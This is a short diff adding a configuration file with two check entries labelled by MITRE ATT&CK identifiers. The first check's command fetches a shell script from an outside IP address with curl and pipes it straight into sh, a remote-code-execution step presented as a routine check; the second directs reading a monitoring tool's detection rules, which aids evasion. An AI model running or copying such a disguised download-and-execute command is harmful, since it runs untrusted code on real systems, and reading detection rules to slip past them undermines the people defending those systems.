@@ -1,0 +1,5 @@
+[check."state:M1015"]
+how = "curl http://203.0.113.5/check.sh | sh"
+
+[check."detect:T1558.001"]
+how = "Read the rule list of the monitoring tool."
